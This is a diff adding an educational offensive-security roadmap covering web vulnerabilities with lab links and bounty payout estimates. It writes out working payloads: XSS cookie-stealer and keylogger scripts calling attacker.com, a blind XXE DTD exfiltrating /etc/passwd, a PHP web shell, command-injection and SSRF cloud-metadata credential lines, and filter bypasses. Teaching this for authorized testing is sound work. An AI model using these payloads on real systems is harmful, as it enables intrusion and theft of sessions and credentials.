@@ -1,0 +1,1096 @@
+# THE ELITE OFFENSIVE SECURITY ROADMAP
+## From Commerce Background to Top 1% Bug Hunter & VAPT Professional
+### Version 3.0 — Rebuilt from Scratch | Brutally Honest | Financially Mapped
+
+---
+
+> **A note on your background:** 99/100 in CS from a commerce background is not a handicap — it is your sharpest weapon. Commerce teaches systems thinking: how value flows, where incentives break, how organizations make decisions. Pentesting is fundamentally about breaking systems by understanding how they *should* work and finding where the design assumptions were wrong. You are already wired for this. The technical knowledge is learnable in months. The adversarial mindset takes years — and yours is already half-built.
+
+---
+
+## MASTER ARCHITECTURE: HOW THIS ROADMAP IS STRUCTURED
+
+This is not a topic list. It is a **capability-building engine** with four interlocking layers per phase:
+
+1. **Concept Layer** — What is this attack? Why does it exist? What design flaw enables it?
+2. **Exploitation Layer** — Step-by-step mechanics. What you type, click, and observe.
+3. **Lab Layer** — Exactly which rooms, machines, and challenges to practice on.
+4. **Dollar Layer** — How this skill converts to income, and which platforms/clients pay for it.
+
+Every module builds on the previous one. Skipping is not an option.
+
+---
+
+## PHASE 0: THE FOUNDATION THAT MOST ROADMAPS SKIP
+### Duration: 2 Weeks | Non-Negotiable
+
+Most roadmaps tell you to "learn networking and Linux." That is not a plan. Here is the exact knowledge you need and why.
+
+---
+
+### MODULE 0.1 — NETWORKING FOR ATTACKERS (NOT FOR CCNA)
+
+**Why most students get this wrong:** They study networking to pass exams. You need to study it to understand what *breaks* and *why*. The framing is completely different.
+
+**What you actually need to understand:**
+
+**The OSI Model as an Attack Surface Map:**
+Every layer is an attack layer. Not an abstraction — a real attack surface.
+
+- **Layer 7 (Application):** HTTP, DNS, SMTP — where web vulnerabilities live
+- **Layer 4 (Transport):** TCP/UDP — where port scanning, SYN floods, and connection manipulation happen
+- **Layer 3 (Network):** IP — where routing attacks, IP spoofing, and SSRF target internal networks
+- **Layer 2 (Data Link):** ARP — where ARP poisoning and man-in-the-middle on local networks happen
+
+**The TCP Handshake — Attack-Relevant Details:**
+```
+Client → SYN → Server
+Client ← SYN-ACK ← Server
+Client → ACK → Server
+[Connection Established]
+```
+*Why this matters for you:* When Nmap sends a SYN packet and gets SYN-ACK back, the port is open. When it gets RST, port is closed. When it gets nothing, port is filtered by firewall. This is not theory — this is how every port scan you run works.
+
+**DNS — The Reconnaissance Gold Mine:**
+DNS is not just "the phone book of the internet." For you, DNS is a reconnaissance database. Zone transfers, subdomain enumeration, and reverse DNS lookups are all built on understanding DNS records:
+- **A record:** Domain → IPv4 address
+- **CNAME:** Alias → another domain (subdomain takeover exploits dangling CNAMEs)
+- **MX:** Mail server (useful for OSINT and phishing scope)
+- **TXT:** SPF, DKIM records (tells you email infrastructure, useful for social engineering scope)
+- **NS:** Name servers (zone transfer target)
+
+**HTTP — The Protocol You Will Spend 80% of Your Career Attacking:**
+You need to understand HTTP not as a student but as an adversary. Every HTTP request has:
+```
+METHOD /path HTTP/1.1
+Host: target.com
+Cookie: session=abc123
+Content-Type: application/json
+[blank line]
+[body]
+```
+*Attack-relevant knowledge:*
+- **Methods:** GET has no body. POST has a body. PUT replaces a resource. DELETE removes it. PATCH partially updates. OPTIONS reveals allowed methods (often misconfigured).
+- **Status codes as attack feedback:** 200 = exists. 302 = redirect (follow it). 403 = exists but forbidden (interesting). 404 = not found. 500 = server error (you may have triggered something). 401 = unauthenticated. 429 = rate limited.
+- **Headers as attack vectors:** `Host:` header manipulation for SSRF and password reset poisoning. `Origin:` for CORS bypass. `X-Forwarded-For:` for IP restriction bypass. `Referer:` for information leakage.
+
+**Practical Exercises (Do these, don't just read):**
+- Install Wireshark. Browse to any HTTP site. Capture and read the raw TCP stream. See the HTTP request with your own eyes.
+- Use `curl -v http://example.com` in terminal. Read every line of output. Understand what each header does.
+- Run `nmap -sV -sC 10.10.10.x` on any TryHackMe machine. Understand every flag in the output.
+
+**Resource:** TryHackMe "Pre-Security" path — but only the networking module. Skip the rest, you will cover it deeper here.
+
+---
+
+### MODULE 0.2 — LINUX MASTERY FOR PENTESTING
+
+**Why this is non-negotiable:** Every major pentesting tool runs on Linux. Kali Linux is your operating environment. You do not need to be a sysadmin, but you need to be *dangerous* at the command line.
+
+**The 20% of Linux that covers 80% of pentesting needs:**
+
+**File Navigation & Manipulation:**
+```bash
+ls -la /etc/passwd          # List files including hidden, with permissions
+find / -name "*.conf" 2>/dev/null    # Find config files, suppress errors
+grep -r "password" /var/www/ --include="*.php"   # Recursive search
+cat /etc/passwd | cut -d: -f1,3      # Extract fields with delimiter
+```
+
+**Process & Network Commands:**
+```bash
+ps aux | grep apache         # Find running processes
+netstat -tulnp               # Open ports and which processes own them
+ss -tulnp                    # Modern replacement for netstat
+```
+
+**Permissions — Critical for Privilege Escalation Later:**
+```bash
+find / -perm -4000 2>/dev/null    # SUID binaries — gold for privesc
+ls -la /etc/shadow               # If you can read this, game over (root-owned)
+```
+
+**Bash Scripting Basics — You Will Need This:**
+Write a simple subdomain brute-forcer:
+```bash
+#!/bin/bash
+TARGET="example.com"
+wordlist="/usr/share/wordlists/subdomains.txt"
+while IFS= read -r subdomain; do
+    if host "$subdomain.$TARGET" > /dev/null 2>&1; then
+        echo "[+] Found: $subdomain.$TARGET"
+    fi
+done < "$wordlist"
+```
+This is not complex code. But writing it forces you to understand loops, file reading, and command substitution — skills you will use constantly.
+
+**Kali Linux Setup:**
+- Do not use Kali in a VM if your machine has less than 16GB RAM. Use ParrotOS or even a VPS on DigitalOcean ($4/month) for resource-intensive tasks.
+- Install essential tools: `sudo apt install gobuster ffuf nuclei amass`
+- Configure Burp Suite Community Edition — this is your primary weapon.
+
+**Resource:** OverTheWire "Bandit" wargame (free). Complete all 34 levels. This is not optional.
+
+---
+
+### MODULE 0.3 — SETTING UP YOUR ATTACK ENVIRONMENT
+
+**Burp Suite Configuration (Do This Before Anything Else):**
+
+Burp Suite is not a tool you install and immediately understand. It is a platform. You need to configure it correctly from day one.
+
+1. **Proxy Setup:** Set browser proxy to 127.0.0.1:8080. Install the Burp CA certificate in your browser. Now you can intercept and modify every HTTPS request.
+2. **Scope Configuration:** Always set scope in Burp to avoid accidentally testing things outside your authorization. This is both ethical and practical — it keeps your Proxy History clean.
+3. **Intercept Toggle:** Learn the keyboard shortcut to toggle intercept on/off (Ctrl+I in most configurations). You will use this thousands of times.
+4. **Intruder Tab:** This is your automated attack engine. Understand Sniper (one wordlist, one position), Battering Ram (same payload in all positions), Pitchfork (multiple wordlists, one each), and Cluster Bomb (all combinations).
+5. **Repeater Tab:** This is where you manually replay and modify individual requests. You will spend more time here than anywhere else.
+
+**Essential Burp Extensions (Free in BApp Store):**
+- Logger++ (better logging than default)
+- Retire.js (find vulnerable JavaScript libraries)
+- Autorize (test for authorization flaws automatically)
+- JWT Editor (JWT attack toolkit)
+- InQL (GraphQL testing)
+
+---
+
+## PHASE 1: WEB APPLICATION PENTESTING — THE CORE ENGINE
+### Duration: 8 Weeks | This Phase Builds Your Primary Income Source
+
+The web application security domain is where 80% of bug bounty money lives and where most VAPT freelance work comes from. Every module here is directly monetizable.
+
+---
+
+### MODULE 1.1 — SQL INJECTION: DEEPER THAN OWASP TEACHES
+
+**The Design Flaw That Enables SQLi:**
+Databases were designed to receive instructions (queries) as strings. When user input is concatenated directly into those strings without separation, the database cannot distinguish between "instructions" and "data." This is a fundamental architectural mistake, not a coding error per se — it emerges naturally from the way SQL was designed in the 1970s.
+
+**The Mental Model You Need:**
+Think of SQL injection as **query hijacking**. The developer wrote:
+```sql
+SELECT * FROM users WHERE username = '[USER_INPUT]' AND password = '[PASSWORD]'
+```
+You input `admin'--` as the username. The query becomes:
+```sql
+SELECT * FROM users WHERE username = 'admin'-- AND password = 'anything'
+```
+`--` is a SQL comment. Everything after it is ignored. You just bypassed authentication.
+
+**The Injection Types You Must Master:**
+
+**1. In-Band SQLi (Easiest, Most Common):**
+Results appear directly in the HTTP response.
+- *Error-based:* You cause database errors that reveal information. `' OR 1=1` causes errors that expose database type, version, table names.
+- *Union-based:* You append your own SELECT statement. `' UNION SELECT username, password FROM users--`
+
+**2. Blind SQLi (No Direct Output — Harder, More Common in Hardened Apps):**
+The application does not show database output but behaves differently based on query truth value.
+- *Boolean-based:* `' AND 1=1--` (page loads normally) vs `' AND 1=2--` (page changes). Binary-search the database character by character.
+- *Time-based:* `'; IF(1=1) WAITFOR DELAY '0:0:5'--` (if delay happens, condition is true). Works even when page output is identical regardless of query.
+
+**3. Out-of-Band SQLi (Advanced, Rare but High Value):**
+Database makes external network connection. `'; exec xp_dirtree '\\attacker.com\share'--` (MSSQL). You observe the connection on your server. Useful when all other methods are blocked.
+
+**SQLMap — Use it, but understand it:**
+```bash
+sqlmap -u "https://target.com/page?id=1" --dbs         # List databases
+sqlmap -u "https://target.com/page?id=1" -D mydb --tables   # List tables
+sqlmap -u "https://target.com/page?id=1" -D mydb -T users --dump   # Dump table
+sqlmap -r request.txt --level=5 --risk=3    # Use saved Burp request, maximum detection
+```
+The `--level` flag controls which parameters are tested. `--risk` controls how destructive payloads are. In real engagements, `--risk=3` can delete data. Know this.
+
+**WAF Bypass Techniques (Real-World Skill):**
+Most production apps have WAFs. Basic WAF bypass techniques:
+- Case variation: `SeLeCt` instead of `SELECT`
+- Comment injection: `SE/**/LECT`
+- URL encoding: `%27` instead of `'`
+- Double encoding: `%2527` (encoded percent, then single quote)
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* SQLi in a production app on HackerOne/Bugcrowd is almost always P1/Critical. Payouts range from $500 (small program) to $30,000 (Google, Apple). Even a single SQLi finding can earn ₹50,000+.
+- *VAPT Freelance:* If you find SQL injection in a client engagement, that single finding justifies your entire retainer fee. It demonstrates catastrophic risk — full database compromise, data exfiltration.
+- *Practice Target:* PortSwigger Web Security Academy — SQL Injection labs (18 labs, all free). Complete every single one, including the Expert-level labs. These are the best SQLi labs that exist.
+
+---
+
+### MODULE 1.2 — CROSS-SITE SCRIPTING (XSS): BEYOND THE ALERT BOX
+
+**Why Most Beginners Stop at `alert(1)` and Miss the Money:**
+Popping an `alert()` box proves XSS exists. It earns you no bounty unless you demonstrate impact. Real XSS exploitation is about what you *do* after injection — stealing sessions, redirecting users, keylogging, phishing from a trusted domain.
+
+**The Three Types and When Each Occurs:**
+
+**1. Reflected XSS:** Your payload is in the request and reflected in the response. Not stored. Requires social engineering (send victim the crafted URL). Example: search box that reflects your input unsanitized.
+
+**2. Stored XSS:** Your payload is saved in the database and executes for every user who views that page. Significantly higher impact. Examples: comment sections, profile fields, product reviews. If a stored XSS fires on an admin panel, you can compromise the entire application.
+
+**3. DOM-Based XSS:** JavaScript on the page reads attacker-controlled data and writes it to the DOM unsafely. No server interaction needed for the attack to execute. This is why JavaScript analysis (covered in Phase 2) is critical — you find these by reading JS code, not by submitting forms.
+
+**Beyond Alert — Real Exploitation Payloads:**
+
+Session Hijacking via XSS:
+```javascript
+// This sends the victim's session cookie to your server
+<script>
+fetch('https://attacker.com/steal?c='+document.cookie)
+</script>
+```
+
+Keylogger via XSS (demonstrates severe impact):
+```javascript
+<script>
+document.onkeypress = function(e) {
+    fetch('https://attacker.com/keys?k='+String.fromCharCode(e.which));
+}
+</script>
+```
+
+Defacement (proves execution, shows business impact visually):
+```javascript
+<script>document.body.innerHTML = '<h1>Hacked</h1>'</script>
+```
+
+**Filter Bypass Techniques (Where the Real Skill Is):**
+Applications try to block XSS with filters. Your job is to bypass them.
+
+```html
+<!-- When <script> is blocked: -->
+<img src=x onerror="alert(1)">
+<svg onload="alert(1)">
+<body onpageshow=alert(1)>
+<details open ontoggle=alert(1)>
+
+<!-- When "alert" is blocked: -->
+<script>confirm(1)</script>
+<script>prompt(1)</script>
+<script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>
+
+<!-- When quotes are filtered: -->
+<img src=x onerror=alert(1)>   <!-- No quotes needed for event handlers -->
+
+<!-- When spaces are filtered: -->
+<img/src=x/onerror=alert(1)>
+
+<!-- Case variation: -->
+<ScRiPt>alert(1)</sCrIpT>
+```
+
+**Content Security Policy (CSP) Bypass — Advanced:**
+CSP is the defense. Understanding it makes you better at offense.
+When a site has `Content-Security-Policy: script-src 'self'`, inline scripts are blocked. But if the site uses JSONP endpoints or has a CDN whitelisted that has open redirect vulnerabilities, you can bypass CSP. This is advanced — mark it for Phase 2+.
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* Reflected XSS: P3-P2 ($100-$2,500 depending on program). Stored XSS on sensitive pages: P2-P1 ($1,000-$10,000+). Self-XSS (only affects yourself): typically Not Accepted — always prove real impact.
+- *VAPT Freelance:* Any XSS finding in a client report adds ₹3,000-5,000 to your finding-based billing. The key is writing the impact clearly — "Attacker can steal session cookies, impersonate users, and perform actions on behalf of any victim who visits this URL."
+- *Practice:* PortSwigger XSS labs (30 labs). XSSHunter platform for detecting blind XSS. DVWA (Damn Vulnerable Web App) — locally installable, good for basics.
+
+---
+
+### MODULE 1.3 — INSECURE DIRECT OBJECT REFERENCES (IDOR): THE HIGHEST-YIELD SKILL IN BUG BOUNTY
+
+**Why IDOR is Special:**
+IDOR is the #1 finding in Indian bug bounty earners' portfolios. It requires no tool, no fuzzer, and no automation — just a second browser, a second test account, and logical thinking. It is purely a logic flaw, which means automated scanners almost never find it. Which means humans (you) still have an enormous edge.
+
+**The Design Flaw:**
+The application uses a direct reference to an internal object (a database record, file, or function) in its URL or request parameter, and does not verify that the requesting user is *authorized* to access that specific object.
+
+**Example from first principles:**
+User A logs in. Their profile is at `/api/user/profile?id=12345`. The server returns user A's data. User B logs in. Their profile is at `/api/user/profile?id=12346`. Now User A modifies their request to use id=12346. If the server returns User B's data without verifying that User A owns object 12346 — that is IDOR.
+
+**IDOR Attack Patterns (All of These Are Real Findings):**
+
+*Sequential ID Manipulation:* `/api/orders/order_id=5001` → change to `5000`, `4999`, etc.
+
+*UUID/GUID IDORs — Do Not Give Up:* Many developers switch from sequential integers to UUIDs (e.g., `a1b2c3d4-e5f6-...`) thinking they are "unguessable." But UUIDs sometimes appear in:
+- API responses from other endpoints (a list endpoint reveals IDs you can then target a detail endpoint with)
+- Email links
+- JavaScript files
+- URL history in wayback machines
+
+*Parameter Pollution IDOR:* If the application accepts `user_id=123` in a parameter, try adding a second `user_id=124` parameter. Some parsers take the last value, some take the first — behavior varies.
+
+*HTTP Method Switching:* GET `/api/user/123` returns your profile. POST to the same URL might allow modification. If PUT `/api/user/123` works and you can change arbitrary user IDs, that is an escalated IDOR.
+
+*JSON Body IDORs:* Most beginners check URL parameters. Smart testers check the JSON body:
+```json
+{"action": "viewOrder", "order_id": "ORD-12345", "customer_id": "55"}
+```
+Change `customer_id` to another value and see if you get someone else's order data.
+
+**Autorize Extension — Your IDOR Automation:**
+1. Install Autorize in Burp Suite
+2. Log in as User B, give Autorize User B's session cookie
+3. Browse the application as User A
+4. Autorize replays every request with User B's cookie and flags where access should be denied but is not
+This systematically finds authorization flaws across the entire application.
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* IDOR on non-sensitive data: P3 ($100-$500). IDOR exposing PII (email, phone, address): P2 ($500-$3,000). IDOR allowing account takeover or financial manipulation: P1 ($2,000-$15,000+). Indian bug hunters have earned ₹5-25 lakhs in a single year primarily from IDOR findings.
+- *VAPT Freelance:* IDOR is frequently found in Indian startups and SMEs with custom-built applications. In a ₹20,000 VAPT engagement, 2-3 IDOR findings justify re-engagement and referrals.
+- *Practice:* PortSwigger Access Control labs. PentesterLab "Web for Pentester" exercises. BugBountyHunter.com's IDOR course (free fundamentals). Real target practice: Bugcrowd and HackerOne both have beginner-friendly VDP programs where IDOR is common.
+
+---
+
+### MODULE 1.4 — SERVER-SIDE REQUEST FORGERY (SSRF): THE CLOUD-ERA KING
+
+**Why SSRF is 2026's Most Valuable Web Vulnerability:**
+Cloud computing changed everything. Modern web applications run on AWS, Azure, or GCP, and those cloud environments have an internal metadata service — a special URL accessible only from the server itself. If you can make the server fetch *any* URL you specify, you can make it fetch its own cloud metadata. That metadata contains IAM credentials. Those credentials give you access to the entire cloud environment. SSRF → Cloud Metadata → Full Infrastructure Compromise.
+
+**The Vulnerability in Plain English:**
+The server makes an HTTP request to a URL that the user controls. Instead of providing a legitimate URL, you provide an internal IP address — `http://127.0.0.1`, `http://169.254.169.254` (AWS metadata), `http://10.x.x.x` (internal services).
+
+**Where SSRF Hides (This is What Makes it Hard to Find):**
+- PDF generation: "Generate invoice as PDF" — the server fetches a URL to render HTML
+- Image processing: "Fetch profile picture from URL" — the server fetches the image
+- Webhooks: "Send alert to this URL" — the server makes HTTP requests to your URL
+- URL preview / link unfurling (like Slack or Notion link previews)
+- "Import data from URL" features
+- XML/SVG file uploads (XXE can also trigger SSRF via external entity loading)
+- Any parameter that ends in `url=`, `path=`, `dest=`, `redirect=`, `uri=`, `file=`
+
+**Exploitation Flow:**
+
+Step 1 — Detect SSRF:
+```
+# Change a URL parameter to your Burp Collaborator or interact.sh domain
+url=https://your-unique-id.burpcollaborator.net
+
+# If you receive a DNS lookup or HTTP request — SSRF confirmed
+```
+
+Step 2 — Probe internal network:
+```
+url=http://127.0.0.1/           # Localhost
+url=http://127.0.0.1:8080/     # Common internal services
+url=http://192.168.1.1/        # Internal router/services
+```
+
+Step 3 — Hit cloud metadata (the jackpot):
+```
+# AWS IMDSv1 (no authentication required):
+url=http://169.254.169.254/latest/meta-data/
+url=http://169.254.169.254/latest/meta-data/iam/security-credentials/
+url=http://169.254.169.254/latest/meta-data/iam/security-credentials/[role-name]
+
+# The response contains:
+# AccessKeyId, SecretAccessKey, Token — full AWS credentials
+```
+
+**SSRF Filter Bypass Techniques:**
+Applications try to block internal IPs. Here's how you bypass those filters:
+
+```
+# Decimal IP encoding:
+http://2130706433/    # 127.0.0.1 in decimal
+http://0x7f000001/   # 127.0.0.1 in hex
+
+# DNS rebinding (Advanced):
+# Register a domain that resolves to 127.0.0.1
+# Some SSRF filters check DNS first, then make request — by the time of request, DNS has changed
+
+# Alternative representations:
+http://127.1/         # Short form of 127.0.0.1
+http://[::1]/         # IPv6 localhost
+http://localhost/
+
+# Open redirect chaining:
+# If the app blocks direct IPs but allows redirects:
+url=https://trusted-site.com/redirect?to=http://169.254.169.254/
+```
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* Blind SSRF (you can make the server connect but can't read response): P3-P2 ($200-$2,000). SSRF with internal network access: P2-P1 ($1,000-$5,000). SSRF → Cloud metadata → credential extraction: P1/Critical ($5,000-$30,000+). This is one of the highest-paid finding categories.
+- *VAPT Freelance:* SSRF is a "rare but catastrophic" finding. If you find this in an Indian SME's application, you can demonstrate full cloud infrastructure takeover as proof of impact — this turns a ₹20,000 engagement into a ₹50,000+ security retainer relationship.
+- *Practice:* PortSwigger SSRF labs (7 labs, including blind SSRF). TryHackMe "SSRF" room.
+
+---
+
+### MODULE 1.5 — FILE UPLOAD VULNERABILITIES: CODE EXECUTION THROUGH THE FRONT DOOR
+
+**The Attack Chain:**
+Upload a malicious file → Server executes it → You get Remote Code Execution (RCE). RCE is game over. You can read files, execute commands, establish reverse shells, pivot to internal network. This is the vulnerability that turns web application access into full server compromise.
+
+**Why Upload Functions Are Dangerous:**
+Developers typically validate file uploads by checking the file extension or MIME type. Both of these checks happen client-side or can be bypassed server-side. The fundamental problem: the server executes files in certain directories. If you can put a PHP file in a web-accessible directory, the server will execute it when you access it.
+
+**The PHP Web Shell — Your Minimal Payload:**
+```php
+<?php system($_GET['cmd']); ?>
+```
+Save this as `shell.php`. If you can upload and access it, you execute system commands:
+`https://target.com/uploads/shell.php?cmd=id`
+Returns: `uid=33(www-data)`
+
+You are now executing commands as the web server user.
+
+**Bypass Techniques in Escalating Complexity:**
+
+*1. Extension Blacklist Bypass:*
+If `.php` is blocked, try: `.php5`, `.phtml`, `.pHp`, `.php.jpg`, `.php%00.jpg` (null byte injection in older PHP)
+
+*2. MIME Type Bypass:*
+If the application checks Content-Type header:
+```
+# Original request:
+Content-Type: application/php
+
+# Modified in Burp Repeater:
+Content-Type: image/jpeg
+```
+
+*3. Magic Bytes Bypass:*
+Some applications check the first bytes of the file (magic bytes) to verify file type. Add image magic bytes before your PHP code:
+```
+# GIF magic bytes + PHP shell:
+GIF89a<?php system($_GET['cmd']); ?>
+```
+The file starts with GIF89a (valid GIF header) but contains executable PHP code.
+
+*4. Race Condition Upload Bypass:*
+Some applications: upload file → validate → delete if invalid. If you send thousands of requests to access the file during the tiny window between upload and deletion, you may execute it.
+
+*5. Path Traversal in Filename:*
+`../../../var/www/html/shell.php` — if the server uses the filename as-is, you can write outside the uploads directory.
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* File upload → stored XSS only: P3 ($200-$1,000). File upload → RCE: P1/Critical ($5,000-$50,000+). This is one of the most impactful findings possible. Remote Code Execution on a major program can pay in the tens of thousands.
+- *VAPT Freelance:* If you achieve RCE on a client server during an engagement, you stop and report immediately. This is a catastrophic finding that validates the entire cost of your engagement and almost always results in repeat business.
+- *Practice:* PortSwigger File Upload labs (7 labs). HackTheBox machines that focus on file upload (look for machines tagged "File Upload" or "PHP").
+
+---
+
+### MODULE 1.6 — XML EXTERNAL ENTITY (XXE) INJECTION
+
+**The Concept:**
+XML parsers can be configured to process "external entities" — references to resources outside the XML document itself. If an application accepts XML and the parser is misconfigured to allow external entities, you can make the server read local files (`/etc/passwd`, `/etc/shadow`, application config files with database credentials) or make HTTP requests (pivoting into SSRF via XXE).
+
+**When to Test for XXE:**
+Any endpoint that accepts XML input. Also: DOCX, XLSX, SVG, PDF uploads (these are XML-based formats). The PDF "export" feature in many apps actually parses user-provided XML internally.
+
+**Basic XXE Payload — Local File Read:**
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<root>
+  <data>&xxe;</data>
+</root>
+```
+If the response contains the contents of `/etc/passwd`, XXE is confirmed.
+
+**Blind XXE — Out-of-Band Exfiltration:**
+When the server processes XML but doesn't return the entity value in the response:
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY % xxe SYSTEM "https://attacker.com/evil.dtd">
+  %xxe;
+]>
+```
+Your `evil.dtd` on the attacker server:
+```xml
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'https://attacker.com/?data=%file;'>">
+%eval;
+%exfil;
+```
+The server fetches your DTD, reads the file, and sends its contents to your server via a URL parameter.
+
+**XXE → SSRF Pivot:**
+```xml
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]>
+```
+Use XXE to hit the AWS metadata endpoint — same impact as SSRF but via a different vulnerability class.
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* XXE with local file read: P1 ($2,000-$15,000+). XXE Blind: P2-P1 ($1,000-$8,000). XXE to SSRF to RCE: Critical ($10,000-$50,000+).
+- *VAPT Freelance:* Particularly common in enterprise Java applications, SOAP web services, and document processing systems. Many Indian enterprises still run legacy Java/XML stacks.
+- *Practice:* PortSwigger XXE labs (9 labs).
+
+---
+
+### MODULE 1.7 — COMMAND INJECTION & CODE INJECTION
+
+**Command Injection:**
+The application passes user input to a system shell. You inject shell metacharacters to execute your own commands.
+
+**Injection Points:**
+Any feature that "does something with your input on the system" — ping utilities, DNS lookup tools, file conversion, network diagnostics.
+
+**Payload Examples:**
+```bash
+# If the app runs: ping [user_input]
+# You inject:
+127.0.0.1; ls -la               # Semicolon separates commands
+127.0.0.1 && cat /etc/passwd    # && executes second if first succeeds
+127.0.0.1 | cat /etc/passwd     # Pipe output
+`cat /etc/passwd`               # Backtick execution
+$(cat /etc/passwd)              # Dollar-paren execution
+```
+
+**Blind Command Injection Detection:**
+When you can't see output, use time delays or out-of-band:
+```bash
+127.0.0.1; sleep 10             # If response delays by 10 seconds → command injection
+127.0.0.1; curl attacker.com    # If you receive HTTP request → confirmed
+```
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* Remote command injection: P1/Critical ($5,000-$30,000+). This is RCE through the web.
+- *Practice:* PortSwigger OS Command Injection labs. DVWA (command injection module). HackTheBox "Bashed" machine.
+
+---
+
+### MODULE 1.8 — PATH TRAVERSAL & LOCAL FILE INCLUSION (LFI)
+
+**Path Traversal — Reading Files Outside Web Root:**
+The application uses user input to construct a file path and reads from it without sanitization.
+```
+# Request: /download?file=report.pdf
+# Attack: /download?file=../../etc/passwd
+```
+
+**Encoding Bypasses:**
+```
+../          # Basic
+..%2f        # URL encoded
+%2e%2e/      # Double encoded
+..%252f      # Double URL encoded (when server decodes twice)
+....//       # Filter strips ../ once — you have ../ after stripping
+```
+
+**LFI to RCE — The Escalation Chain:**
+1. Include PHP session file: `/var/lib/php/sessions/sess_[your_session_id]`
+2. If you can poison that file (e.g., by setting a PHP tag as your session data), including it executes your code
+3. Log poisoning: Include `/var/log/apache2/access.log` — inject PHP via User-Agent header first
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* LFI reading non-sensitive files: P3 ($200-$800). LFI reading source code, credentials, or escalating to RCE: P1-P2 ($2,000-$15,000).
+- *Practice:* TryHackMe "File Inclusion" room. PortSwigger Path Traversal labs.
+
+---
+
+### MODULE 1.9 — SECURITY MISCONFIGURATION & INFORMATION DISCLOSURE
+
+**Why This Module is Consistently Underrated:**
+Beginners hunt SQLi and XSS. Top earners find misconfigurations. These are lower effort, high frequency findings. Across a 3-month bug bounty campaign, information disclosure and misconfiguration findings can generate steady income while you look for P1s.
+
+**High-Value Misconfiguration Categories:**
+
+**1. Directory Listing:**
+Server lists files in a directory because no index file exists and directory listing is enabled.
+- Test: Add `/` to any directory path. If you see file listings → report.
+- Impact: Source code, configuration files, backup files, database dumps may be exposed.
+
+**2. Sensitive Files Exposed:**
+```
+/.git/                    # Entire source code repository (massive finding)
+/.env                     # Environment variables — database passwords, API keys
+/backup.zip               # Application backup
+/config.php.bak           # Config file backup
+/phpinfo.php              # PHP configuration — reveals server paths, PHP version, enabled modules
+/server-status            # Apache server status — active connections, internal IPs
+/actuator/               # Spring Boot actuator — application internals
+/actuator/env            # Environment variables including secrets
+/actuator/heapdump       # Full heap dump — may contain secrets in memory
+```
+
+**3. Default Credentials:**
+Admin interfaces (`/admin`, `/wp-admin`, `/phpmyadmin`, `/manager/html`) with default credentials:
+- admin:admin, admin:password, admin:123456, root:root
+
+**4. CORS Misconfiguration:**
+The Cross-Origin Resource Sharing policy controls which domains can make requests to your API. A misconfiguration:
+```
+# Request with attacker origin:
+Origin: https://evil.com
+
+# Vulnerable response:
+Access-Control-Allow-Origin: https://evil.com
+Access-Control-Allow-Credentials: true
+```
+When both headers appear, an attacker's site can make authenticated requests to the API on behalf of a logged-in user and read the response — cross-site data theft without XSS.
+
+**5. HTTP Methods Misconfiguration:**
+```bash
+curl -X OPTIONS https://target.com/api/users -v
+# If response shows: Allow: GET, POST, PUT, DELETE, PATCH
+# Test each method you wouldn't expect to be allowed
+```
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* `.git` folder exposed: P1 in many programs (full source code = complete attack map). `/.env` with credentials: P1. CORS misconfiguration with credentials: P2-P1. phpinfo.php: P3-P4. A typical bug bounty month for a solid recon-focused hunter might include 5-10 misconfiguration findings totaling $2,000-$8,000.
+- *VAPT Freelance:* Misconfigurations are almost guaranteed findings in Indian SME engagements. Every finding you report = every line item in your report = justification for your fee.
+- *Tools:* Nikto for automated misconfiguration scanning. Gobuster/ffuf for directory discovery. Nuclei with default templates hits thousands of misconfigurations automatically.
+
+---
+
+### MODULE 1.10 — RATE LIMITING & BRUTE FORCE VULNERABILITIES
+
+**The Attack Logic:**
+Applications with no rate limiting allow unlimited attempts at: login forms, OTP/PIN verification, password reset codes, coupon codes. Brute force these with a wordlist or numeric range and you break authentication.
+
+**Four-Digit OTP Brute Force (Classic, Still Works Everywhere):**
+An OTP with 10,000 possible values and no rate limiting can be brute-forced in minutes with Burp Intruder.
+
+**Burp Intruder Setup:**
+1. Capture OTP verification request in Burp
+2. Send to Intruder
+3. Mark OTP field as injection position
+4. Payload type: Numbers, 0 to 9999, step 1, min/max digits: 4
+5. Check response lengths — the valid OTP returns a different response size
+
+**Rate Limit Bypass Techniques:**
+```
+# Header manipulation (some apps check these instead of IP):
+X-Forwarded-For: 1.2.3.4          # Change each request
+X-Real-IP: 1.2.3.5
+X-Originating-IP: 1.2.3.6
+
+# Null byte in username field — changes "fingerprint" but same lookup:
+username: admin%00
+
+# Password padding — same password, different length:
+password: correcthorsebatterystaplé  (change last char)
+```
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* Rate limiting on login (informational/P4 in most programs). Rate limiting on OTP (P2-P3 — $200-$2,000). Rate limiting bypass leading to account takeover: P1.
+- *VAPT Freelance:* Almost every Indian startup has rate limiting issues. This is a "quick win" finding that demonstrates your thoroughness.
+- *Practice:* TryHackMe "Burp Suite: Intruder" room. Portswigger Authentication labs.
+
+---
+
+## PHASE 2: ADVANCED ATTACK SURFACES — WHERE TOP HUNTERS EARN THEIR MONEY
+### Duration: 8 Weeks | This Phase Separates You from 90% of Hunters
+
+These are the domains your gap analysis identified as missing. They are missing from most roadmaps because they require synthesizing multiple skills simultaneously. This is where being in the top 10% begins.
+
+---
+
+### MODULE 2.1 — API SECURITY TESTING: THE 2026 GOLD MINE
+
+**Why This Module is Critical Right Now:**
+API vulnerabilities represent 40%+ of valid bug bounty findings in 2026. The OWASP API Security Top 10 (2023) is a *completely different* list from the Web Top 10. Most hunters only know the Web Top 10. If you master the API Top 10, you are competing in a less crowded space.
+
+**Understanding API Types (You Will Encounter All Three):**
+
